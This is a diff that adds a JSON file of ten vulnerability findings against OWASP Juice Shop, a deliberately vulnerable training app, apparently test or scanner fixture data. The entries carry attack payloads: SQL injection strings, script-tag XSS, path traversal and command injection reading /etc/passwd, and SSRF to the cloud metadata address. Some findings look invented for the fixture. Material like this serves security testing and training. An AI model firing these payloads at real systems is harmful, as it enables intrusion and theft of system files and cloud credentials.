@@ -1,0 +1,127 @@
+{
+  "application": "OWASP Juice Shop",
+  "version": "v14.0.0",
+  "description": "OWASP Juice Shop is the most vulnerable web application on the Internet",
+  "vulnerabilities": [
+    {
+      "id": "JUICE-SHOP-001",
+      "type": "SQL Injection",
+      "subtype": "error-based",
+      "url": "http://localhost:3000/#/search",
+      "parameter": "q",
+      "payload": "' OR 1=1--",
+      "severity": "high",
+      "cwe": "CWE-89",
+      "exploitable": true,
+      "evidence": "MySQL syntax error in response"
+    },
+    {
+      "id": "JUICE-SHOP-002",
+      "type": "XSS",
+      "subtype": "reflected",
+      "url": "http://localhost:3000/#/search",
+      "parameter": "q",
+      "payload": "<script>alert(1)</script>",
+      "severity": "medium",
+      "cwe": "CWE-79",
+      "exploitable": true,
+      "evidence": "Payload reflected in response"
+    },
+    {
+      "id": "JUICE-SHOP-003",
+      "type": "XSS",
+      "subtype": "DOM-based",
+      "url": "http://localhost:3000/#/search",
+      "parameter": "q",
+      "payload": "#<script>alert(1)</script>",
+      "severity": "medium",
+      "cwe": "CWE-79",
+      "exploitable": true,
+      "evidence": "Location.hash vulnerability"
+    },
+    {
+      "id": "JUICE-SHOP-004",
+      "type": "Path Traversal",
+      "subtype": "unix",
+      "url": "http://localhost:3000/file/uploads",
+      "parameter": "file",
+      "payload": "../../../etc/passwd",
+      "severity": "high",
+      "cwe": "CWE-22",
+      "exploitable": true,
+      "evidence": "root:x:0:0:root:/root:/bin/bash"
+    },
+    {
+      "id": "JUICE-SHOP-005",
+      "type": "Server-Side Request Forgery",
+      "subtype": "HTTP",
+      "url": "http://localhost:3000/#/basket",
+      "parameter": "basketId",
+      "payload": "http://169.254.169.254/latest/meta-data/",
+      "severity": "high",
+      "cwe": "CWE-918",
+      "exploitable": true,
+      "evidence": "Cloud metadata exposed"
+    },
+    {
+      "id": "JUICE-SHOP-006",
+      "type": "Command Injection",
+      "subtype": "unix",
+      "url": "http://localhost:3000/#/contact",
+      "parameter": "comment",
+      "payload": "; cat /etc/passwd",
+      "severity": "high",
+      "cwe": "CWE-77",
+      "exploitable": true,
+      "evidence": "Command output in response"
+    },
+    {
+      "id": "JUICE-SHOP-007",
+      "type": "SQL Injection",
+      "subtype": "boolean-based",
+      "url": "http://localhost:3000/#/login",
+      "parameter": "email",
+      "payload": "' AND 1=1--",
+      "severity": "high",
+      "cwe": "CWE-89",
+      "exploitable": true,
+      "evidence": "Response differs based on condition"
+    },
+    {
+      "id": "JUICE-SHOP-008",
+      "type": "SQL Injection",
+      "subtype": "time-based",
+      "url": "http://localhost:3000/#/login",
+      "parameter": "email",
+      "payload": "' AND SLEEP(5)--",
+      "severity": "high",
+      "cwe": "CWE-89",
+      "exploitable": true,
+      "evidence": "Response delayed by 5 seconds"
+    },
+    {
+      "id": "JUICE-SHOP-009",
+      "type": "XSS",
+      "subtype": "stored",
+      "url": "http://localhost:3000/#/product/1",
+      "parameter": "comment",
+      "payload": "<script>alert(1)</script>",
+      "severity": "medium",
+      "cwe": "CWE-79",
+      "exploitable": true,
+      "evidence": "Script executes when comment is viewed"
+    },
+    {
+      "id": "JUICE-SHOP-010",
+      "type": "Broken Access Control",
+      "subtype": "IDOR",
+      "url": "http://localhost:3000/#/basket",
+      "parameter": "basketId",
+      "payload": "1",
+      "severity": "high",
+      "cwe": "CWE-639",
+      "exploitable": true,
+      "evidence": "Can access another user's basket"
+    }
+  ]
+}
